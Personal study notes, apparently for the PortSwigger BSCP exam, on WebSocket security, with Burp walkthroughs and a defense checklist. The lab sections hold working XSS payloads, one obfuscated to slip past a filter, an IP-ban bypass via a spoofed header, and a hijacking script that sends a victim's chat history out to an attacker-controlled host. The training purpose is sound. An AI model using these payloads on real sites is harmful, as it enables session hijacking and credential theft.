@@ -1,0 +1,366 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WebSockets — BSCP Study Notes</title>
+<meta name="description" content="BSCP study notes on WebSockets: how they work, manipulating traffic in Burp, exploiting messages and handshakes, and cross-site WebSocket hijacking.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+
+<div class="topbar">
+  <div class="brand"><span class="dot"></span>BSCP Study Notes <span class="sub">// module 02</span></div>
+  <nav>
+    <a href="../index.html">Modules</a>
+    <a href="https://portswigger.net/web-security/websockets" target="_blank" rel="noopener">Academy source ↗</a>
+  </nav>
+  <button class="menu-btn" aria-label="Toggle contents">☰</button>
+</div>
+<div class="progress-rail"><div class="progress-fill"></div></div>
+
+<div class="page">
+
+  <aside class="toc">
+    <div class="toc-label">On this page</div>
+    <ol>
+      <li class="grp">Basics</li>
+      <li><a href="#what-are-websockets">What is a WebSocket</a></li>
+      <li><a href="#manipulating-traffic">Manipulating traffic in Burp</a></li>
+
+      <li class="grp">Vulnerabilities</li>
+      <li><a href="#websocket-vulns">What can go wrong</a></li>
+      <li><a href="#exploiting-messages">Exploiting messages (stored XSS)</a></li>
+      <li><a href="#exploiting-handshake">Exploiting the handshake</a></li>
+      <li><a href="#cswsh">Cross-site WebSocket hijacking</a></li>
+      <li><a href="#cswsh-lab">CSWSH — full walkthrough</a></li>
+
+      <li class="grp">Defense</li>
+      <li><a href="#securing">Securing a WebSocket</a></li>
+    </ol>
+  </aside>
+
+  <main class="content">
+
+    <div class="module-head">
+      <div class="term-prompt"><span class="p1">root@bscp</span><span class="p2">:~$</span> open modules/websockets.md</div>
+      <div class="eyebrow">module 02 · websockets</div>
+      <h1>WebSockets</h1>
+      <p class="lede">
+        How WebSocket connections work, how to see and edit that traffic in
+        Burp Suite, and the vulnerability classes that show up in this
+        long-lived, two-way channel — including the WebSocket-specific one:
+        cross-site WebSocket hijacking.
+      </p>
+    </div>
+
+    <!-- ============ BASICS ============ -->
+    <section class="topic" id="what-are-websockets">
+      <h2><span class="num">01</span> What is a WebSocket</h2>
+      <p class="desc">A connection that stays open, instead of one request-response and done.</p>
+
+      <p>Normal HTTP works like sending a letter: you send a request, the server sends
+      back a response, then the connection closes. Want to talk again? Send another
+      letter (another request).</p>
+
+      <p>A <strong>WebSocket</strong> is more like a phone call you never hang up. Once
+      connected, the line stays open, and <strong>both sides can send messages at any
+      time</strong> — the server doesn't have to wait for you to ask before it sends
+      something. This is why chat apps, live notifications, price tickers, and
+      multiplayer games use WebSockets: they need real-time updates without the
+      browser constantly asking "anything new yet?".</p>
+
+      <h3>It starts life as a normal HTTP request</h3>
+      <p>A WebSocket connection begins with a regular HTTP request that asks to
+      "upgrade" to WebSocket. This is called the <strong>handshake</strong>.</p>
+      <div class="term">
+        <div class="term-bar"><span class="tag">handshake flow</span></div>
+        <pre>1. Browser sends an HTTP request with:  <span class="hl">Upgrade: websocket</span>
+2. Server agrees, replies:              <span class="hl2">101 Switching Protocols</span>
+3. From here on: a WebSocket connection, not HTTP</pre>
+      </div>
+      <p>Remembering that the handshake is just HTTP matters later — it means the
+      handshake carries normal HTTP headers and cookies, and it's where a specific
+      vulnerability (cross-site WebSocket hijacking, further down) lives.</p>
+
+      <div class="callout tip">
+        <span class="k">the big idea for testing</span>
+        <p>Almost any vulnerability that exists in regular HTTP can also exist over
+        WebSockets — SQL injection, XSS, access control issues, and so on. The
+        payloads and detection techniques you already know still apply. What
+        changes is <em>how you see and edit the traffic</em>, and a couple of new
+        risks that come from the connection being long-lived and two-way.</p>
+      </div>
+
+      <div class="burpcard">
+        <div class="bh">Burp walkthrough — spotting WebSocket traffic</div>
+        <ol class="steps">
+          <li>Open the target in Burp's browser.</li>
+          <li>Use the feature that you suspect relies on live updates (e.g. a chat box).</li>
+          <li>Go to <code>Proxy → WebSockets history</code> — entries here confirm the app uses WebSockets.</li>
+          <li>The handshake request itself still shows up in <code>Proxy → HTTP history</code>, with status <code>101</code>.</li>
+        </ol>
+      </div>
+    </section>
+
+    <section class="topic" id="manipulating-traffic">
+      <h2><span class="num">02</span> Manipulating traffic in Burp</h2>
+      <p class="desc">Three tools: intercept, replay, and handshake editing.</p>
+
+      <h3>1. Intercept and modify messages live</h3>
+      <p>Same idea as intercepting a normal HTTP request, but for messages flowing
+      through an already-open WebSocket connection.</p>
+      <div class="burpcard">
+        <div class="bh">Burp walkthrough — intercept</div>
+        <ol class="steps">
+          <li>Open Burp's browser, use the WebSocket feature to confirm it's active (<code>WebSockets history</code>).</li>
+          <li><code>Proxy → Intercept</code>, make sure interception is <strong>on</strong>.</li>
+          <li>When a message is sent (from browser or server), it appears in the Intercept tab — view or edit it.</li>
+          <li>Click <strong>Forward</strong> to send it on.</li>
+        </ol>
+        <div class="callout tip"><span class="k">tip</span><p>Under <code>Settings → WebSocket interception rules</code> you can choose to intercept only client→server, only server→client, or both.</p></div>
+      </div>
+
+      <h3>2. Replay and craft new messages with Repeater</h3>
+      <div class="burpcard">
+        <div class="bh">Burp walkthrough — Repeater</div>
+        <ol class="steps">
+          <li>In <code>WebSockets history</code> (or the Intercept tab), right-click a message → <strong>Send to Repeater</strong>.</li>
+          <li>Edit the message and send it — you can send it repeatedly, since the connection stays open.</li>
+          <li>You can also write a brand-new message and choose which direction to send it (to the server, or to the client).</li>
+          <li>The <strong>History</strong> panel in Repeater shows every message on that connection — yours, plus anything the browser or server generated.</li>
+          <li>Right-click any past message → <strong>Edit and resend</strong>.</li>
+        </ol>
+      </div>
+
+      <h3>3. Manipulate the handshake itself</h3>
+      <p>Sometimes the message isn't the problem — the handshake that <em>opened</em> the
+      connection is. You'd want to edit it when:</p>
+      <ul>
+        <li>it gives you more attack surface to test (headers, cookies, parameters)</li>
+        <li>an attack drops your connection and you need a new one</li>
+        <li>a token in the original handshake is stale and needs refreshing</li>
+      </ul>
+      <div class="burpcard">
+        <div class="bh">Burp walkthrough — handshake wizard</div>
+        <ol class="steps">
+          <li>Send a WebSocket message to Repeater as above.</li>
+          <li>Click the <strong>pencil icon</strong> next to the WebSocket URL.</li>
+          <li>Pick one: <strong>Attach to an existing connected WebSocket</strong>, <strong>Clone a connected WebSocket</strong>, or <strong>Reconnect to a disconnected WebSocket</strong>.</li>
+          <li>For Clone/Reconnect, the wizard shows the full handshake request — edit headers, cookies, or tokens as needed.</li>
+          <li>Click <strong>Connect</strong>. If it succeeds, the new connection is ready to use in Repeater.</li>
+        </ol>
+      </div>
+    </section>
+
+    <!-- ============ VULNERABILITIES ============ -->
+    <section class="topic" id="websocket-vulns">
+      <h2><span class="num">03</span> What can go wrong</h2>
+      <p class="desc">Three broad categories — all familiar, just delivered differently.</p>
+      <ul>
+        <li><strong>Unsafe server-side processing</strong> — input sent over a WebSocket can still lead to SQL injection or XXE if it's used unsafely.</li>
+        <li><strong>Blind vulnerabilities</strong> — some issues don't show up in the WebSocket response at all, so you may need <strong>out-of-band techniques (OAST)</strong>, like Burp Collaborator, to confirm them.</li>
+        <li><strong>Data sent on to other users</strong> — if attacker-controlled data travels over a WebSocket to other users (e.g. a chat message broadcast to everyone in the room), it can lead to stored XSS or other client-side issues.</li>
+      </ul>
+    </section>
+
+    <section class="topic" id="exploiting-messages">
+      <h2><span class="num">04</span> Exploiting messages (stored XSS example)</h2>
+      <p class="desc">Most input-based bugs in WebSockets are found by editing the message content.</p>
+
+      <p>Example: a chat app sends this over a WebSocket when you type a message:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">sent</span></div>
+      <pre>{"message":"Hello Carlos"}</pre></div>
+      <p>The server forwards it to another user, whose browser renders it as:</p>
+      <div class="term"><div class="term-bar"><span class="tag res">rendered</span></div>
+      <pre>&lt;td&gt;Hello Carlos&lt;/td&gt;</pre></div>
+      <p>If nothing sanitizes this along the way, sending this instead triggers XSS in
+      the other user's browser:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">payload</span></div>
+      <pre>{"message":"<span class="hl">&lt;img src=1 onerror='alert(1)'&gt;</span>"}</pre></div>
+      <p><code>src=1</code> is not a real image, so it fails to load — which fires the
+      <code>onerror</code> event, running the JavaScript inside it.</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — live chat XSS via WebSocket message</div>
+        <p style="color:var(--text-mute); font-size:.88rem; margin-bottom:.6rem;">Goal: trigger <code>alert()</code> in the support agent's browser.</p>
+        <ol class="steps">
+          <li>Send a chat message, then check <code>WebSockets history</code> to confirm it goes over a WebSocket.</li>
+          <li>Send a message containing a <code>&lt;</code> character through the normal chat box.</li>
+          <li>Check that message in WebSockets history — notice the client-side JavaScript already HTML-encoded the <code>&lt;</code> before sending it.</li>
+          <li>This means typing a payload directly into the chat box won't work — the client encodes it first. So instead: turn on <code>Proxy → Intercept</code>, and send another chat message.</li>
+          <li>Edit the intercepted message to: <code>&lt;img src=1 onerror='alert(1)'&gt;</code></li>
+          <li>Forward it. An alert fires in your own browser — and the same message reaches the support agent, so it fires there too.</li>
+        </ol>
+        <div class="callout warn"><span class="k">why this matters</span><p>Client-side encoding only stops payloads typed through the UI. Intercepting in Burp edits the message <em>after</em> the client-side code has already run, so it bypasses that layer entirely. The server has to sanitize the input itself — client-side encoding alone is not real protection.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="exploiting-handshake">
+      <h2><span class="num">05</span> Exploiting the handshake</h2>
+      <p class="desc">Some bugs only show up by editing the handshake, not the messages.</p>
+      <p>These usually involve design flaws such as:</p>
+      <ul>
+        <li>trusting HTTP headers for security decisions (e.g. <code>X-Forwarded-For</code> for IP-based checks)</li>
+        <li>session handling that's tied entirely to the handshake's session context</li>
+        <li>extra attack surface from custom headers the application adds itself</li>
+      </ul>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — bypassing an IP ban + a broken XSS filter</div>
+        <p style="color:var(--text-mute); font-size:.88rem; margin-bottom:.6rem;">Same goal as before: trigger <code>alert()</code> in the support agent's browser, but this time there's an aggressive XSS filter in the way.</p>
+        <ol class="steps">
+          <li>Send a chat message, confirm it's a WebSocket message, send it to Repeater.</li>
+          <li>Try a basic payload: <code>&lt;img src=1 onerror='alert(1)'&gt;</code></li>
+          <li>The filter blocks it — and terminates your WebSocket connection.</li>
+          <li>Click <strong>Reconnect</strong> — it fails, because your IP has now been banned.</li>
+          <li>Open the handshake wizard (pencil icon), add a header to spoof your IP:
+            <code>X-Forwarded-For: 1.1.1.1</code></li>
+          <li>Click <strong>Connect</strong> — the server trusts this header for the ban check, so the connection succeeds again.</li>
+          <li>Send an obfuscated payload that the filter doesn't recognise:
+            <code>&lt;img src=1 oNeRrOr=alert`1`&gt;</code></li>
+        </ol>
+        <h4>Why the obfuscated payload works</h4>
+        <ul>
+          <li><strong>Mixed-case <code>oNeRrOr</code></strong> — HTML attribute names are case-insensitive, so the browser still reads this as <code>onerror</code>. A filter doing a simple case-sensitive text match misses it.</li>
+          <li><strong>Backtick instead of brackets — <code>alert\`1\`</code></strong> — this is valid JavaScript (a tagged template literal) that still calls <code>alert</code>, without using the <code>(</code> <code>)</code> characters a filter might be looking for.</li>
+        </ul>
+        <div class="callout"><span class="k">root cause</span><p>The filter blocks specific known patterns (a blocklist) instead of properly encoding output based on context. Blocklists are easy to miss cases for — same lesson as the allowlist-vs-blocklist point from the API Testing module.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="cswsh">
+      <h2><span class="num">06</span> Cross-site WebSocket hijacking (CSWSH)</h2>
+      <p class="desc">CSRF, but on a WebSocket handshake — and it hits back with two-way access.</p>
+
+      <p>Quick refresher on CSRF: a malicious site tricks your browser into sending a
+      request to another site, and the browser automatically attaches your session
+      cookie for that site. If the target only trusts the cookie (no CSRF token),
+      the attacker's site can trigger actions "as you" — but can't read the
+      response, because of the browser's same-origin protections. It's a
+      one-way attack.</p>
+
+      <p><strong>CSWSH is the same idea, applied to the WebSocket handshake</strong> — but
+      because a WebSocket connection is two-way and stays open, the attacker's page
+      can also <strong>read every message that comes back</strong>. That's what makes it
+      more dangerous than ordinary CSRF.</p>
+
+      <div class="term">
+        <div class="term-bar"><span class="tag">why it's worse than CSRF</span></div>
+        <pre>CSRF:   attacker → forces one request      → can't read the reply
+CSWSH:  attacker → forces a WebSocket open  → CAN read everything sent back</pre>
+      </div>
+
+      <h3>When a handshake is vulnerable</h3>
+      <p>Same condition as regular CSRF: the handshake relies <strong>only on a cookie</strong>
+      for the session, with no CSRF token or other unpredictable value.</p>
+      <div class="term"><div class="term-bar"><span class="tag">example — vulnerable handshake</span></div>
+      <pre>GET /chat HTTP/1.1
+Host: normal-website.com
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: wDqumtseNBJdhkihL6PW7w==
+Connection: keep-alive, Upgrade
+<span class="hl">Cookie: session=KOsEJNuflw4Rd9BDNrVmvwBF9rEijeE2</span>
+Upgrade: websocket</pre></div>
+      <div class="callout warn"><span class="k">don't get confused</span><p><code>Sec-WebSocket-Key</code> is not a security token — it's a random value that only exists to avoid caching-proxy bugs. If the cookie is the only thing tying this request to a session, this handshake is vulnerable.</p></div>
+
+      <h3>Impact</h3>
+      <ul>
+        <li><strong>Unauthorized actions</strong> — if the app performs sensitive actions based on client-sent messages, the attacker can send those same messages cross-domain, as the victim.</li>
+        <li><strong>Data theft</strong> — if the server sends sensitive data back over the connection (e.g. chat history), the attacker's page can read and exfiltrate it, since the connection runs inside the victim's session.</li>
+      </ul>
+    </section>
+
+    <section class="topic" id="cswsh-lab">
+      <h2><span class="num">06.1</span> CSWSH — full walkthrough</h2>
+      <p class="desc">Steal a victim's chat history, then use it to log into their account.</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — cross-site WebSocket hijacking</div>
+
+        <h4>Step 1 — understand the normal flow</h4>
+        <ol class="steps">
+          <li>Send a chat message, then reload the page.</li>
+          <li>In <code>WebSockets history</code>, notice a <code>"READY"</code> message is sent — this is what tells the server to send back the past chat history.</li>
+          <li>In <code>HTTP history</code>, find the WebSocket handshake request — notice it has no CSRF token, only a session cookie.</li>
+        </ol>
+
+        <h4>Step 2 — build the attack page</h4>
+        <p>Right-click the handshake request → <strong>Copy URL</strong>. Then, on the exploit
+        server, use this template in the "Body" field:</p>
+        <div class="term"><div class="term-bar"><span class="tag">payload</span></div>
+        <pre>&lt;script&gt;
+    var ws = new WebSocket('wss://YOUR-LAB-ID.web-security-academy.net/chat');
+    ws.onopen = function() {
+        ws.send("READY");
+    };
+    ws.onmessage = function(event) {
+        fetch('https://YOUR-COLLABORATOR-ID.oastify.com', {
+            method: 'POST', mode: 'no-cors', body: event.data
+        });
+    };
+&lt;/script&gt;</pre></div>
+
+        <h4>What each part does</h4>
+        <ul>
+          <li><code>new WebSocket('wss://...')</code> — opens a WebSocket connection to the target. Use <code>wss://</code>, not <code>https://</code>.</li>
+          <li><code>ws.onopen</code> — as soon as the connection opens, send <code>"READY"</code> to trigger the server into sending back chat history.</li>
+          <li><code>ws.onmessage</code> — runs every time a message arrives from the server (i.e. every chat history item).</li>
+          <li><code>fetch(...)</code> — since the attacker can't watch the victim's browser directly, each incoming message is forwarded out to a server the attacker controls (here, <strong>Burp Collaborator</strong>), so it can be read later from the Collaborator log.</li>
+        </ul>
+
+        <h4>Step 3 — test it on yourself first</h4>
+        <ol class="steps">
+          <li>Click <strong>View exploit</strong> to run it in your own browser/session.</li>
+          <li>Poll for interactions in the <strong>Collaborator</strong> tab — you should see one HTTP request per chat message, each with the message content in the request body.</li>
+        </ol>
+
+        <h4>Step 4 — deliver it to the victim</h4>
+        <ol class="steps">
+          <li>Go back to the exploit server and deliver the exploit to the victim.</li>
+          <li>Poll Collaborator again — new interactions appear, this time containing the <strong>victim's</strong> chat history.</li>
+          <li>One of the leaked messages contains the victim's username and password.</li>
+          <li>Use those credentials to log into the victim's account.</li>
+        </ol>
+        <div class="callout tip"><span class="k">why this works</span><p>The WebSocket connection opened from the attacker's page runs inside the victim's session (their cookie is attached automatically), so the server treats the "READY" request as coming from the victim — and replies with the victim's data.</p></div>
+      </div>
+    </section>
+
+    <!-- ============ DEFENSE ============ -->
+    <section class="topic" id="securing">
+      <h2><span class="num">07</span> Securing a WebSocket</h2>
+      <p class="desc">A short checklist — each line maps back to a vulnerability above.</p>
+
+      <ul>
+        <li><strong>Use <code>wss://</code></strong> (WebSocket over TLS) — <code>ws://</code> sends everything, including cookies and messages, in plain text over the network.</li>
+        <li><strong>Hard-code the WebSocket URL.</strong> Never build it from user-controlled input — that opens the door to redirecting the connection somewhere the attacker controls.</li>
+        <li><strong>Protect the handshake against CSRF.</strong> Require a CSRF token or check the <code>Origin</code> header, instead of relying on the cookie alone — this is what stops cross-site WebSocket hijacking.</li>
+        <li><strong>Treat all WebSocket data as untrusted, in both directions.</strong> Validate/sanitize input coming from the client (stops SQLi/XXE), and properly encode output going to the client (stops stored XSS) — client-side encoding alone is not enough, since it can be bypassed by editing the message directly in a proxy.</li>
+      </ul>
+
+      <div class="callout">
+        <span class="k">the one-line summary</span>
+        <p>WebSocket security is regular web security fundamentals — validate input, encode
+        output, protect sessions from CSRF, use TLS — applied to a connection that stays
+        open and talks in both directions. The extra risk comes entirely from those two
+        properties: it stays open longer, and the server can push data back unprompted.</p>
+      </div>
+    </section>
+
+    <div class="callout" style="margin-top:3rem;">
+      <span class="k">module status</span>
+      <p>This module is complete, covering the basics through cross-site WebSocket hijacking and defenses.</p>
+    </div>
+
+  </main>
+</div>
+
+<footer>
+  personal BSCP prep notes · hosted on GitHub Pages
+</footer>
+
+<script src="../assets/script.js"></script>
+</body>
+</html>
